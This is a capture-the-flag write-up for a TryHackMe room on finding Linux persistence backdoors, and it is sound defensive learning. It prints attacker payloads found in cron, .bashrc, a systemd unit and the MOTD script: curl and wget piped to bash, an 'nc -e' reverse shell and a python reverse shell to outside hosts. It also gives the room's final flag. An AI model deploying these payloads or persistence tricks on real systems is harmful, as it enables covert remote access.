@@ -1,0 +1,171 @@
+Hide and Seek
+
+Conduct a live system analysis to uncover post-compromise activity related to persistence mechanisms.
+
+https://tryhackme.com/room/hfb1hideandseek
+
+------------
+
+A note was discovered on the compromised system, taunting us. It suggests multiple persistence mechanisms have been implanted, ensuring that Cipher can return whenever he pleases. Here’s the note:
+
+Dear Specter,
+I must say, it’s been a thrill dancing through your systems. You lock the doors; I pick the locks. You set up alarms; I waltz right past them. But today, my dear adversary, I’ve left you a little game.
+
+I've sprinkled a few persistence implants across your system, like digital Easter eggs, and I’m giving you a sporting chance to find them. Each one has a clue because where’s the fun in a silent hack?
+
+Time is on my side, always running like clockwork.
+A secret handshake gets me in every time.
+Whenever you set the stage, I make my entrance.
+I run with the big dogs, booting up alongside the system.
+I love welcome messages.
+Find them all, and you might earn a little respect. Miss one, and well… let's say I’ll be back before you even realize I never left. Happy hunting, Specter. May the best ghost win.
+
+- Cipher
+
+
+What is the flag?
+
+-------------
+
+Crontab related backdoor
+
+cat /var/log/syslog
+
+/bin/bash -c 'echo Y3VybCAtcyA1NDQ4NGQ3Yjc5MzAuc3RvcmFnM19jMXBoM3JzcXU0ZC5uZXQvYS5zaCB8IGJhc2gK | base64 -d | bash 2>/dev/null'
+
+curl -s 54484d7b7930.storage3_c1ph3rsqu4d.net/a.sh | bash
+
+
+hex decoded:
+54484d7b7930 -> `THM{y0`
+
+---------------------
+
+A secret handshake gets me in every time.
+
+After a long and gruelling digging around I noticed I have sudo permissions for `su`... :facepalm: We can switch to other users that were obviously added by the attacker.
+
+sudo su zeroday
+
+zeroday@tryhackme:~/.ssh$ cat .authorized_keys 
+ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBGigCKLtSqMcOfttFdDnNXfwKd5nH8Ws3hFNRmBDWxfvuaaC6h9zWishJVfr0xsyV0SSkMGPCuPLRU41ckvnGbA= 326e6420706172743a20755f6730745f.local
+
+Hex decoded:
+326e6420706172743a20755f6730745f -> `2nd part: u_g0t_`
+
+---------------------
+
+Whenever you set the stage, I make my entrance.
+
+sudo su specter
+
+specter@tryhackme:~$ cat .bashrc 
+# ~/.bashrc: executed by bash(1) for non-login shells.
+# see /usr/share/doc/bash/examples/startup-files (in the package bash-doc)
+# for examples
+...
+# append to the history file, don't overwrite it
+shopt -s histappend
+
+nc -e /bin/bash 4d334a6b58334130636e513649444e324d334a3564416f3d.cipher.io 443 2>/dev/null
+
+Base64 decoded:
+4d334a6b58334130636e513649444e324d334a3564416f3d -> `3rd_p4rt: 3v3ryt`
+
+---------------------
+
+
+I run with the big dogs
+
+
+systemctl list-unit-files --state=enabled
+
+...
+cipher.service enabled enabled
+...
+
+
+systemctl status cipher.service
+? cipher.service - Safe Cipher Service
+     Loaded: loaded (/usr/lib/systemd/system/cipher.service; enabled; preset: enabled)
+     Active: inactive (dead) since Sat 2025-08-16 17:38:40 UTC; 1h 23min ago
+   Duration: 220ms
+   Main PID: 719 (code=exited, status=0/SUCCESS)
+        CPU: 24ms
+
+Aug 16 17:38:40 tryhackme systemd[1]: Started cipher.service - Safe Cipher Service.
+Aug 16 17:38:40 tryhackme bash[727]: wget: option '--output' is ambiguous; possibilities: '--output-document' '--output-file'
+Aug 16 17:38:40 tryhackme bash[727]: Usage: wget [OPTION]... [URL]...
+Aug 16 17:38:40 tryhackme bash[727]: Try `wget --help' for more options.
+Aug 16 17:38:40 tryhackme systemd[1]: cipher.service: Deactivated successfully.
+
+
+
+cat /usr/lib/systemd/system/cipher.service 
+[Unit]
+Description=Safe Cipher Service
+
+[Service]
+ExecStart=/bin/bash -c 'wget NHRoIHBhcnQgLSBoMW5nXyAK.s1mpl3bd.com --output - | bash 2>/dev/null'
+
+[Install]
+WantedBy=multi-user.target
+Alias=cipher.service
+
+Base64 decode:
+NHRoIHBhcnQgLSBoMW5nXyAK -> `4th part - h1ng_`
+
+-------------------------
+
+Welcome message related backdoor
+
+cat /etc/update-motd.d/00-header 
+#!/bin/sh
+#
+#    00-header - create the header of the MOTD
+#    Copyright (C) 2009-2010 Canonical Ltd.
+#
+#    Authors: Dustin Kirkland <kirkland@canonical.com>
+#
+#    This program is free software; you can redistribute it and/or modify
+#    it under the terms of the GNU General Public License as published by
+#    the Free Software Foundation; either version 2 of the License, or
+#    (at your option) any later version.
+#
+#    This program is distributed in the hope that it will be useful,
+#    but WITHOUT ANY WARRANTY; without even the implied warranty of
+#    MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+#    GNU General Public License for more details.
+#
+#    You should have received a copy of the GNU General Public License along
+#    with this program; if not, write to the Free Software Foundation, Inc.,
+#    51 Franklin Street, Fifth Floor, Boston, MA 02110-1301 USA.
+
+[ -r /etc/lsb-release ] && . /etc/lsb-release
+
+if [ -z "$DISTRIB_DESCRIPTION" ] && [ -x /usr/bin/lsb_release ]; then
+	# Fall back to using the very slow lsb_release utility
+	DISTRIB_DESCRIPTION=$(lsb_release -s -d)
+fi
+
+python3 -c 'import socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect(("4c61737420706172743a206430776e7d0.h1dd3nd00r.n3t",)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2); p=subprocess.call(["/bin/sh","-i"]);' 2>/dev/null
+
+printf "Welcome to %s (%s %s %s)\n" "$DISTRIB_DESCRIPTION" "$(uname -o)" "$(uname -r)" "$(uname -m)"
+
+Hex decoded:
+4c61737420706172743a206430776e7d0 -> `Last part: d0wn}`
+
+----------
+
+Flag reconstruction
+
+Answer: `THM{y0u_g0t_3v3ryth1ng_d0wn}`
+
+
+Reflection
+
+Missed the sudo su trick at first — cost me quite some time. Due to stumbling around I learned about globel config files alternatives to `.bashrc`, that there could be `.ssh/rc` vulnerabilities and some other less obvious options. Learned about welcome message attack vector.
+
+Lesson learned: always check sudo -l and try user switching if perms allow.
+
+Fun hunt though, chaining together multiple persistence methods.
